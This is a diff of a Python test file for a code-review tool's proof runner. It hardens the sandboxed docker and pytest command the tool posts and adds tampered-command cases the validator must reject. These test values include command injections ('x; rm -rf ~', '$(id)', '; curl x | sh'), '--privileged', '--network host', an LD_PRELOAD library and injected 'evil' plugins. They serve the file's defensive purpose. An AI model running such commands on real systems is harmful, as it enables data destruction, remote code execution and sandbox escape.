@@ -28,10 +28,17 @@ from ido.proof.runners import (
     posted_command,
 )
 from ido.proof.stage import ProofConfig
-from ido.proof.vet import vet_js_test, vet_python_test, vet_test_code
+from ido.proof.vet import RepoIndex, vet_js_test, vet_python_test, vet_test_code
 from ido.review.poster import proof_block
 
-SHOP = frozenset({"shop"})
+# the PR head tree the vetter resolves imports against (round 4)
+SHOP = RepoIndex.from_files(
+    {
+        "src/shop/__init__.py": "",
+        "src/shop/cart.py": "class Cart:\n    def total(self):\n        return 0\n",
+        "src/shop/refund.py": "def refundable(a, b, c):\n    return max(c, a - b)\n",
+    }
+)
 
 
 def _py(body: str) -> str:
@@ -438,8 +445,11 @@ def test_js_inside_the_grammar_is_postable(name: str) -> None:
         (
             "python",
             "test_ido_proof_f_1.py",
-            f"-e PYTHONPATH=/src/src {DEFAULT_POSTED_IMAGE_PYTHON}",
-            "python -B -m pytest -q -p no:cacheprovider --noconftest test_ido_proof_f_1.py",
+            f"-e PYTEST_DISABLE_PLUGIN_AUTOLOAD=1 {DEFAULT_POSTED_IMAGE_PYTHON}",
+            'python -I -B -c \'import sys, pytest; sys.path += ["/src", "/src/src"]; '
+            'sys.exit(pytest.main(["-q", "-p", "no:cacheprovider", "--noconftest", '
+            '"-c", "/dev/null", "-o", "addopts=", "--import-mode=append", '
+            '"--rootdir=/src", "--confcutdir=/src", "test_ido_proof_f_1.py"]))\'',
         ),
         (
             "javascript",
@@ -468,7 +478,7 @@ def test_posted_command_is_a_throwaway_offline_container(
 
 def test_posted_images_come_from_config_and_bad_names_fall_back() -> None:
     cmd = posted_command("python", "t.py", image_python="ghcr.io/acme/py-pytest:3.12")
-    assert " ghcr.io/acme/py-pytest:3.12 python -B -m pytest" in cmd
+    assert " ghcr.io/acme/py-pytest:3.12 python -I -B -c " in cmd
     cmd = posted_command("javascript", "t.mjs", image_node="node:22-alpine@sha256:abc")
     assert " node:22-alpine@sha256:abc node --test t.mjs" in cmd
     for bad in ("x; rm -rf ~", "$(id)", "--privileged", "img with space", ""):
@@ -501,10 +511,18 @@ def test_proof_config_reads_the_posted_images(monkeypatch) -> None:
         posted_command("python", "t.py") + "; curl x | sh",
         posted_command("python", "t.py").replace("--network none", "--network host"),
         posted_command("python", "t.py").replace("/src:ro", "/src"),
-        posted_command("python", "t.py").replace("PYTHONPATH=/src/src", "LD_PRELOAD=/src/x.so"),
-        posted_command("javascript", "t.mjs").replace(
-            " node:22", " -e PYTHONPATH=/src/src node:22"
+        posted_command("python", "t.py").replace(
+            "PYTEST_DISABLE_PLUGIN_AUTOLOAD=1", "LD_PRELOAD=/src/x.so"
         ),
+        posted_command("python", "t.py").replace("python -I -B", "python -B"),
+        posted_command("python", "t.py").replace('"--noconftest", ', ""),
+        posted_command("python", "t.py").replace('"/dev/null"', '"pytest.ini"'),
+        posted_command("python", "t.py").replace("sys.path += [", "sys.path[:0] = ["),
+        posted_command("python", "t.py").replace('"t.py"', '"t.py", "-p", "evil"'),
+        posted_command("javascript", "t.mjs").replace(
+            " node:22", " -e PYTEST_DISABLE_PLUGIN_AUTOLOAD=1 node:22"
+        ),
+        posted_command("javascript", "t.mjs") + " --import=./evil.mjs",
         "",
     ],
 )
@@ -544,11 +562,14 @@ def test_comment_omits_the_build_hint_for_a_configured_image() -> None:
     assert cmd in block and PYTHON_IMAGE_BUILD not in block
 
 
-def test_node_comment_uses_node_22_alpine() -> None:
+def test_node_comment_shows_failure_output_only() -> None:
+    """Round 4 (6 Dec 2026): JS / TS proof test code is never posted, even when
+    it is inside the grammar: failure output plus a pointer to the dashboard."""
     cmd = posted_command("javascript", "ido_proof_f.test.mjs")
     block = proof_block(_proof(language="javascript", command=cmd, test_code="test('t', () => 1);"))
-    assert "node:22-alpine node --test ido_proof_f.test.mjs" in block
-    assert PYTHON_IMAGE_BUILD not in block
+    assert "Failure output:" in block and "Test available in the Ido dashboard." in block
+    assert "test('t'" not in block and "docker run" not in block
+    assert "```js" not in block and PYTHON_IMAGE_BUILD not in block
 
 
 @pytest.mark.parametrize(
@@ -559,7 +580,7 @@ def test_a_bare_or_foreign_command_is_never_posted(command: str) -> None:
     """A row stored before this change (bare command) or an edited one: the
     test and the command are not shown at all, only the proof line."""
     block = proof_block(_proof(command=command))
-    assert "```" not in block
+    assert "```python" not in block and "```sh" not in block
     if command:
         assert command not in block
     assert "def test_x" not in block
